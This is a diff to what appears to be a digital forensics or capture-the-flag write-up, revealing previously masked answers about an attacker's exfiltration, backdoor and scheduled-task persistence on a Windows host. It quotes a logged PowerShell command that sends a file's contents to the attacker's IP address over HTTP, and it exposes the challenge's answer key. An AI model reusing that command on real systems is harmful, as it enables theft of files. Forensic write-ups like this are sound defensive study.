@@ -80,36 +80,36 @@
 <tr>
 <td><strong>Q1</strong></td>
 <td>What is the IP address of the attacker (IP)?</td>
-<td><code>192.168.XX.XXX</code></td>
+<td><code>192.168.31.132</code></td>
 </tr>
 <tr>
 <td><strong>Q2</strong></td>
 <td>What is the full path of the file the attacker exfiltrated?</td>
-<td><code>C:\Users\Immortal_ibr\Desktop\Xxxxxxxxx xxxx\xxxxxx.txt</code></td>
+<td><code>C:\Users\Immortal_ibr\Desktop\Important docs\secure.txt</code></td>
 </tr>
 <tr>
 <td><strong>Q3</strong></td>
 <td>What is the exact content of the exfiltrated file?</td>
-<td><code>very_xxxxxxxxx_xxxxx_xx_xxxxxxxxxxx</code></td>
+<td><code>very_important_piece_of_information</code></td>
 </tr>
 <tr>
 <td><strong>Q4</strong></td>
 <td>What is the full path of the installed backdoor?</td>
-<td><code>C:\Users\Immortal_ibr\Xxxxxxxxx\xxxxxx.exe</code></td>
+<td><code>C:\Users\Immortal_ibr\Documents\xxxxxx.exe</code></td>
 </tr>
 <tr>
 <td><strong>Q5</strong></td>
-<td>What is the name of the malicious thing the attacker used for peresistance?</td>
-<td><code>Xxxxxxx</code></td>
+<td>What is the name of the malicious thing the attacker used for persistence?</td>
+<td><code>Updater</code></td>
 </tr>
 <tr>
 <td><strong>Q6</strong></td>
-<td>What is the Mitre technique that the attacker used in peresistance?</td>
-<td><code>Txxxx.xxx</code></td>
+<td>What is the Mitre technique that the attacker used in persistence?</td>
+<td><code>T1053.005</code></td>
 </tr>
 <tr>
 <td><strong>Q7</strong></td>
-<td>What is the trigger of the schedule task?</td>
+<td>What is the trigger of the scheduled task?</td>
 <td><code>LogonTrigger</code></td>
 </tr>
 </tbody>
@@ -204,16 +204,16 @@
 Fully Qualified Error ID = WebCmdletWebResponseException,Microsoft.PowerShell.Commands.InvokeWebRequestCommand
 
 Context:
-    Host Application = powershell.exe Invoke-WebRequest https://192.168.xx.xxx:8080/?ex=$(Get-Content C:\Users\Immortal_ibr\Desktop\Important docs\secure.txt)
+    Host Application = powershell.exe Invoke-WebRequest https://192.168.31.132:8080/?ex=$(Get-Content C:\Users\Immortal_ibr\Desktop\Important docs\secure.txt)
     User = DESKTOP-MMN0N2M\Immortal_ibr
 </code></pre></div>
 <h4 id="analytical-findings_1">Analytical Findings:</h4>
 <ol>
 <li>
-<p><strong>Attacker C2 / Exfiltration Endpoint:</strong> <code>192.168.xx.xxx</code> (listening on port <code>8080</code>).</p>
+<p><strong>Attacker C2 / Exfiltration Endpoint:</strong> <code>192.168.31.132</code> (listening on port <code>8080</code>).</p>
 </li>
 <li>
-<p><strong>Target File for Exfiltration:</strong> <code>C:\Users\Immortal_ibr\Desktop\Important docs\xxxxx.txt</code>.</p>
+<p><strong>Target File for Exfiltration:</strong> <code>C:\Users\Immortal_ibr\Desktop\Important docs\secure.txt</code>.</p>
 </li>
 </ol>
 <h3 id="phase-4-recovering-the-exfiltrated-file-via-mft-carving-q3">Phase 4: Recovering the Exfiltrated File via <code>$MFT</code> Carving (Q3)</h3>
